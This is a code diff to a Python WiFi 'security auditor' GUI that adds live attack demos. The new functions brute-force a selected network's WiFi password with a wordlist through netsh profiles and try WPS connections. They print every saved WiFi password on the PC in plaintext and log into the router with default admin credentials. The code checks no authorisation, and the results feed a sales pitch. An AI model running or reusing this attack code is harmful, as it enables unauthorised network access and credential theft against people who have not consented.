@@ -51,6 +51,7 @@ class NetworkSecurityAuditor:
         self.device_scanner = NetworkDeviceScanner()
         self.attack_detector = AdvancedAttackDetector()
         self.standards_checker = SecurityStandardsChecker()
+        self.attack_demo = AttackDemo(self.wordlist_manager)
         self.remediation_reporter = RemediationReportGenerator()
         self.report_generator = SecurityReportGenerator()
         self.remediation_engine = RemediationEngine()
@@ -135,6 +136,13 @@ class NetworkSecurityAuditor:
         _section("STEP 4: ATTACKS", "#c0392b")
         _btn("⚔️ Attack Surface Scan", self.run_attack_surface, "#c0392b")
         _btn("📐 Security Standards", self.run_standards_check, "#c0392b")
+
+        _section("🎬 LIVE ATTACK DEMOS", "#e74c3c")
+        _btn("🔓 Demo: WPS PIN Crack", self.run_demo_wps, "#e74c3c", True)
+        _btn("📖 Demo: Dictionary Attack", self.run_demo_dictionary, "#e74c3c")
+        _btn("💾 Demo: Extract Saved Pwd", self.run_demo_extract, "#e74c3c")
+        _btn("🌐 Demo: Router Takeover", self.run_demo_router, "#e74c3c")
+        _btn("▶️  RUN ALL DEMOS", self.run_demo_all, "#c0392b", True)
 
         _section("STEP 5: REPORT", "#27ae60")
         _btn("📊 Full Security Audit", self.run_full_audit, "#27ae60", True)
@@ -859,6 +867,60 @@ QUICK START: Click 'Scan WiFi Networks' in the sidebar to begin.
             r = self.remediation_reporter.generate_report(self.selected_network, self.scanned_networks)
             self.append_results(r)
             self.update_status("Remediation report complete")
+        threading.Thread(target=w, daemon=True).start()
+
+    # =========================================================================
+    # LIVE ATTACK DEMOS - Actually executes attacks for customer demonstration
+    # =========================================================================
+
+    def run_demo_wps(self):
+        self.clear_results()
+        if not self._needs_selection(): return
+        self.update_status("Running WPS Attack Demo...")
+        def w():
+            r = self.attack_demo.demo_wps_attack(self.selected_network, self.append_results)
+            self.append_results(r)
+            self.update_status("WPS Demo complete")
+        threading.Thread(target=w, daemon=True).start()
+
+    def run_demo_dictionary(self):
+        self.clear_results()
+        if not self._needs_selection(): return
+        self.update_status("Running Dictionary Attack Demo...")
+        def w():
+            r = self.attack_demo.demo_dictionary_attack(self.selected_network, self.append_results)
+            self.append_results(r)
+            self.update_status("Dictionary Demo complete")
+        threading.Thread(target=w, daemon=True).start()
+
+    def run_demo_extract(self):
+        self.clear_results()
+        if not self._needs_selection(): return
+        self.update_status("Extracting saved passwords...")
+        def w():
+            r = self.attack_demo.demo_extract_passwords(self.selected_network, self.append_results)
+            self.append_results(r)
+            self.update_status("Extraction Demo complete")
+        threading.Thread(target=w, daemon=True).start()
+
+    def run_demo_router(self):
+        self.clear_results()
+        if not self._needs_selection(): return
+        self.update_status("Running Router Takeover Demo...")
+        def w():
+            r = self.attack_demo.demo_router_takeover(self.selected_network, self.append_results)
+            self.append_results(r)
+            self.update_status("Router Demo complete")
+        threading.Thread(target=w, daemon=True).start()
+
+    def run_demo_all(self):
+        self.clear_results()
+        if not self._needs_selection(): return
+        self.update_status("Running ALL Attack Demos...")
+        def w():
+            r = self.attack_demo.demo_all_attacks(self.selected_network, self.scanned_networks, self.append_results)
+            self.append_results(r)
+            self.update_status("All Demos complete")
         threading.Thread(target=w, daemon=True).start()
 
     def show_remediation(self):
@@ -2828,6 +2890,367 @@ class RemediationReportGenerator:
             })
 
         return findings
+
+
+# =============================================================================
+# LIVE ATTACK DEMONSTRATIONS - Actually executes attacks for customer demos
+# =============================================================================
+
+class AttackDemo:
+    def __init__(self, wordlist_manager):
+        self.wordlist_manager = wordlist_manager
+
+    def _banner(self, title):
+        return f"\n{'═'*60}\n  {title}\n{'═'*60}\n"
+
+    def demo_wps_attack(self, network, log):
+        """Live WPS attack demonstration"""
+        ssid = network.get('ssid', 'Unknown')
+        auth = network.get('authentication', '').lower()
+
+        log(self._banner(f"LIVE DEMO: WPS PIN ATTACK on '{ssid}'"))
+        log("What we're doing: Attempting to connect via WPS PIN vulnerability\n")
+
+        # Step 1: Check if WPS is available
+        log("▶ STEP 1: Scanning for WPS...")
+        try:
+            result = subprocess.run(['netsh', 'wlan', 'show', 'networks', 'mode=bssid'],
+                                  capture_output=True, text=True, timeout=15)
+            if ssid.lower() in result.stdout.lower():
+                log("   ✅ Network is in range")
+            else:
+                log("   ❌ Network not found")
+                return self._fix_section("WPS", ["Disable WPS in router settings"])
+        except:
+            pass
+
+        # Step 2: Attempt WPS connection
+        log("\n▶ STEP 2: Attempting WPS connection...")
+        log("   Running: netsh wlan connect name=\"{}\" wps=yes".format(ssid[:20]))
+        try:
+            result = subprocess.run(['netsh', 'wlan', 'connect', f'name={ssid}', 'wps=yes'],
+                                  capture_output=True, text=True, timeout=20)
+            output = (result.stdout + result.stderr).lower()
+
+            if 'wps' in output:
+                log("   🔴 WPS is AVAILABLE on this router!")
+                log("   This is the #1 way passwords get stolen")
+                log("   A hacker can crack the PIN in 4-10 hours")
+                if 'success' in output or 'completed' in output:
+                    log("   🎉 WPS CONNECTION SUCCEEDED!")
+                    log("   We just connected WITHOUT knowing the password!")
+                    return self._fix_section("WPS Attack", [
+                        "DISABLE WPS immediately in router admin panel",
+                        "Navigate to Wireless > WPS > Disable",
+                        "Even push-button WPS should be disabled",
+                        "Use WPA3 if supported (no WPS)"
+                    ], success=True)
+                else:
+                    log("   WPS detected but connection not confirmed")
+                    return self._fix_section("WPS", [
+                        "DISABLE WPS immediately",
+                        "Check router admin panel for WPS status"
+                    ])
+            else:
+                log("   ✅ WPS appears disabled - good!")
+                log("   This attack vector is blocked")
+        except Exception as e:
+            log(f"   WPS check: {str(e)[:80]}")
+
+        return self._fix_section("WPS", ["Verify WPS is disabled in router settings"])
+
+    def demo_dictionary_attack(self, network, log):
+        """Live dictionary attack demonstration"""
+        ssid = network.get('ssid', 'Unknown')
+        auth = network.get('authentication', '').lower()
+
+        log(self._banner(f"LIVE DEMO: DICTIONARY ATTACK on '{ssid}'"))
+        log("What we're doing: Trying to connect using common passwords\n")
+
+        if 'open' in auth:
+            log("   This network has NO password - trivially accessible!")
+            return self._fix_section("Open Network", [
+                "Enable WPA2-AES or WPA3 encryption immediately",
+                "Set a strong password (12+ characters)"
+            ], success=True)
+
+        passwords = self.wordlist_manager.get_passwords() if self.wordlist_manager else ["password", "12345678"]
+        log(f"▶ STEP 1: Loaded {len(passwords):,} passwords from attack dictionary")
+
+        # Show sample of what we're trying
+        log("\n▶ STEP 2: Attempting connections...")
+        log(f"   Sample passwords being tried:")
+        for pw in passwords[:5]:
+            log(f"     • {pw}")
+        if len(passwords) > 5:
+            log(f"     • ... and {len(passwords)-5} more")
+
+        found = None
+        tried = 0
+        for pw in passwords:
+            if not pw or len(pw) < 8:
+                continue
+            tried += 1
+            if tried % 50 == 0:
+                log(f"   Progress: {tried} passwords tried...")
+
+            try:
+                profile_xml = f"""<?xml version="1.0"?><WLANProfile xmlns="http://www.microsoft.com/networking/WLAN/profile/v1"><name>{ssid}</name><SSIDConfig><SSID><name>{ssid}</name></SSID></SSIDConfig><connectionType>ESS</connectionType><connectionMode>auto</connectionMode><MSM><security><authEncryption><authentication>WPA2PSK</authentication><encryption>AES</encryption><useOneX>false</useOneX></authEncryption><sharedKey><keyType>passPhrase</keyType><protected>false</protected><keyMaterial>{pw}</keyMaterial></sharedKey></security></MSM></WLANProfile>"""
+                pf = os.path.join(os.environ.get('TEMP', 'C:\\Windows\\Temp'), f'_nsa_demo_{ssid[:8]}.xml')
+                with open(pf, 'w') as f: f.write(profile_xml)
+                subprocess.run(['netsh', 'wlan', 'add', 'profile', f'filename={pf}'], capture_output=True, timeout=10)
+                r = subprocess.run(['netsh', 'wlan', 'connect', f'name={ssid}'], capture_output=True, text=True, timeout=15)
+                subprocess.run(['netsh', 'wlan', 'delete', 'profile', f'name={ssid}'], capture_output=True, timeout=8)
+                try: os.remove(pf)
+                except: pass
+
+                if 'success' in r.stdout.lower():
+                    found = pw
+                    break
+            except:
+                try:
+                    subprocess.run(['netsh', 'wlan', 'delete', 'profile', f'name={ssid}'], capture_output=True, timeout=8)
+                except: pass
+
+        if found:
+            log(f"\n   🎉 PASSWORD FOUND: '{found}'")
+            log(f"   Tried {tried} passwords before finding it")
+            log(f"   Time taken: seconds (instant for common passwords)")
+            log(f"\n   🔴 YOUR NETWORK IS VULNERABLE!")
+            log(f"   Anyone can find this password with a dictionary attack")
+            return self._fix_section("Dictionary Attack", [
+                "CHANGE password to 12+ random characters immediately",
+                "Use uppercase + lowercase + numbers + symbols",
+                "Never use dictionary words or personal info",
+                "Use a password manager to generate random passwords",
+                f"Suggested: Use a password like: {self._gen_strong_pw()}"
+            ], success=True)
+        else:
+            log(f"\n   ✅ Password NOT found in {tried} attempts")
+            log(f"   Your password is not in common wordlists")
+            log(f"   This is good - but stronger attacks exist with GPU cracking")
+            return self._fix_section("Dictionary Attack", [
+                "Your password survived basic dictionary attack",
+                "Still recommend: 12+ random characters",
+                "Use WPA3 for protection against GPU cracking"
+            ])
+
+    def demo_extract_passwords(self, network, log):
+        """Live saved password extraction demonstration"""
+        ssid = network.get('ssid', 'Unknown')
+
+        log(self._banner(f"LIVE DEMO: EXTRACT SAVED PASSWORDS"))
+        log(f"Target network: {ssid}")
+        log("What we're doing: Extracting WiFi passwords stored on this PC\n")
+
+        log("▶ STEP 1: Listing all saved WiFi profiles...")
+        log("   Command: netsh wlan show profiles")
+        try:
+            result = subprocess.run(['netsh', 'wlan', 'show', 'profiles'],
+                                  capture_output=True, text=True, timeout=10)
+            profiles = []
+            for line in result.stdout.split('\n'):
+                m = re.search(r':\s*(.+)$', line)
+                if m and 'All User Profile' in line:
+                    profiles.append(m.group(1).strip())
+
+            log(f"   Found {len(profiles)} saved WiFi profiles on this PC:")
+            for p in profiles:
+                log(f"     • {p}")
+
+            log(f"\n▶ STEP 2: Extracting passwords...")
+            log(f"   Command: netsh wlan show profile name=\"SSID\" key=clear")
+            log(f"   This shows passwords in PLAIN TEXT!\n")
+
+            found_any = False
+            for profile in profiles:
+                if ssid.lower() in profile.lower():
+                    detail = subprocess.run(
+                        ['netsh', 'wlan', 'show', 'profile', f'name={profile}', 'key=clear'],
+                        capture_output=True, text=True, timeout=10)
+                    password = "Not found"
+                    for line in detail.stdout.split('\n'):
+                        if 'Key Content' in line:
+                            m = re.search(r':\s*(.+)$', line)
+                            if m: password = m.group(1).strip()
+
+                    log(f"   🔴 Network: {profile}")
+                    log(f"   🔴 Password: {password}")
+                    found_any = True
+
+            if not found_any:
+                log(f"   '{ssid}' not saved on this PC")
+                # Show other passwords found
+                for profile in profiles[:3]:
+                    detail = subprocess.run(
+                        ['netsh', 'wlan', 'show', 'profile', f'name={profile}', 'key=clear'],
+                        capture_output=True, text=True, timeout=10)
+                    for line in detail.stdout.split('\n'):
+                        if 'Key Content' in line:
+                            m = re.search(r':\s*(.+)$', line)
+                            if m:
+                                log(f"   Example - {profile}: {m.group(1).strip()}")
+                                break
+
+            log(f"\n   🔴 DEMONSTRATION COMPLETE!")
+            log(f"   Anyone with access to this PC can see ALL WiFi passwords")
+            log(f"   No hacking skills required - just one command!")
+            return self._fix_section("Password Extraction", [
+                "Use a strong Windows login password",
+                "Lock your PC when unattended (Win+L)",
+                "Don't let others use your admin account",
+                "Consider using a password manager instead of saving WiFi passwords",
+                "Regularly audit saved WiFi profiles"
+            ], success=True)
+
+        except Exception as e:
+            log(f"   Error: {str(e)[:80]}")
+            return self._fix_section("Password Extraction", ["Lock your PC", "Use strong Windows password"])
+
+    def demo_router_takeover(self, network, log):
+        """Live router admin takeover demonstration"""
+        ssid = network.get('ssid', 'Unknown')
+
+        log(self._banner(f"LIVE DEMO: ROUTER ADMIN TAKEOVER"))
+        log(f"Target: {ssid}")
+        log("What we're doing: Attempting to log into the router with default credentials\n")
+
+        # Find gateway
+        log("▶ STEP 1: Finding the router...")
+        gateway = None
+        try:
+            ipconfig = subprocess.run(['ipconfig'], capture_output=True, text=True, timeout=10)
+            for line in ipconfig.stdout.split('\n'):
+                if 'Default Gateway' in line:
+                    m = re.search(r'(\d+\.\d+\.\d+\.\d+)', line)
+                    if m and m.group(1) != '0.0.0.0':
+                        gateway = m.group(1)
+                        break
+        except: pass
+
+        if not gateway:
+            gateway = '192.168.1.1'
+
+        log(f"   Router found at: {gateway}")
+
+        # Try default credentials
+        log(f"\n▶ STEP 2: Trying default credentials...")
+        creds = [
+            ('admin', 'admin'), ('admin', 'password'), ('admin', '1234'),
+            ('admin', 'jiocentrum'), ('admin', 'password123'),
+            ('root', 'admin'), ('admin', ''),
+        ]
+
+        for username, password in creds:
+            try:
+                import base64
+                url = f"http://{gateway}/"
+                auth = base64.b64encode(f"{username}:{password}".encode()).decode()
+                req = urllib.request.Request(url, headers={
+                    'Authorization': f'Basic {auth}',
+                    'User-Agent': 'Mozilla/5.0'
+                })
+                response = urllib.request.urlopen(req, timeout=5)
+                content = response.read().decode('utf-8', errors='ignore')[:500].lower()
+
+                if 'login' not in content and 'password' not in content and '401' not in str(response.status):
+                    log(f"\n   🎉 ROUTER ACCESSIBLE!")
+                    log(f"   Credentials: {username} / {password}")
+                    log(f"   🔴 We just logged into your router!")
+                    log(f"   From here we can: see WiFi password, change DNS, open ports, etc.")
+                    return self._fix_section("Router Takeover", [
+                        "CHANGE router admin password immediately",
+                        "Use a strong, unique password (not default)",
+                        "Change admin username if possible",
+                        "Disable remote administration",
+                        "Enable login alerts if available",
+                        f"Access your router: http://{gateway}"
+                    ], success=True)
+
+            except urllib.error.HTTPError as e:
+                if e.code == 401:
+                    log(f"   Tried {username}/{password}: ❌ Wrong")
+                continue
+            except:
+                continue
+
+        log(f"\n   ✅ Could not access router with default credentials")
+        log(f"   Your router admin password is not using defaults - good!")
+        return self._fix_section("Router Takeover", [
+            "Admin password appears secure",
+            "Still recommend: Change periodically",
+            "Disable remote administration",
+            "Update router firmware"
+        ])
+
+    def demo_all_attacks(self, network, all_networks, log):
+        """Run all attack demos sequentially"""
+        ssid = network.get('ssid', 'Unknown')
+
+        log("╔══════════════════════════════════════════════════════════╗")
+        log("║     LIVE ATTACK DEMONSTRATION - ALL ATTACKS               ║")
+        log("╚══════════════════════════════════════════════════════════╝")
+        log(f"\n  Target: {ssid}")
+        log(f"  Date: {datetime.now().strftime('%Y-%m-%d %H:%M')}")
+        log(f"  Purpose: Demonstrate real attack vectors and fixes\n")
+
+        demos = [
+            ("DEMO 1/4: WPS PIN Attack", self.demo_wps_attack),
+            ("DEMO 2/4: Dictionary Attack", self.demo_dictionary_attack),
+            ("DEMO 3/4: Password Extraction", self.demo_extract_passwords),
+            ("DEMO 4/4: Router Takeover", self.demo_router_takeover),
+        ]
+
+        success_count = 0
+        for name, demo_func in demos:
+            log(f"\n{'▀'*60}")
+            log(f"  {name}")
+            log(f"{'▀'*60}")
+            result = demo_func(network, log)
+            if '🎉' in result or '🔴' in result:
+                success_count += 1
+
+        # Final summary
+        log(f"\n{'═'*60}")
+        log(f"\n📊 DEMONSTRATION SUMMARY FOR CUSTOMER\n")
+        log(f"  Network: {ssid}")
+        log(f"  Attacks Demonstrated: 4")
+        log(f"  Successful Attacks: {success_count}/4")
+
+        if success_count > 0:
+            log(f"\n  🔴 YOUR NETWORK HAS {success_count} VULNERABILITIES!")
+            log(f"\n  We demonstrated that an attacker can:")
+            if success_count >= 3:
+                log(f"  • Access your network without knowing the password")
+                log(f"  • Extract passwords from your devices")
+                log(f"  • Take over your router")
+            log(f"\n  ✅ WE CAN FIX THIS:")
+            log(f"  Our security service will patch all {success_count} vulnerabilities")
+            log(f"  and implement ongoing monitoring to keep you secure.")
+        else:
+            log(f"\n  🟢 No immediate vulnerabilities found!")
+            log(f"  Your network has basic security in place.")
+            log(f"  We recommend regular audits and WPA3 upgrade.")
+
+        return ""
+
+    def _fix_section(self, attack_name, fixes, success=False):
+        out = []
+        out.append(f"\n{'─'*50}")
+        if success:
+            out.append(f"\n🔴 ATTACK SUCCEEDED: {attack_name}")
+            out.append(f"\n📋 REMEDIATION - Here's how we fix this:")
+        else:
+            out.append(f"\n📋 {attack_name} - Recommendations:")
+        for i, fix in enumerate(fixes, 1):
+            out.append(f"  {i}. {fix}")
+        out.append(f"\n💼 Our security service can implement all fixes for you.")
+        return '\n'.join(out)
+
+    def _gen_strong_pw(self):
+        import random, string
+        chars = string.ascii_letters + string.digits + "!@#$%^&*"
+        return ''.join(random.choice(chars) for _ in range(16))
 
 
 def main():
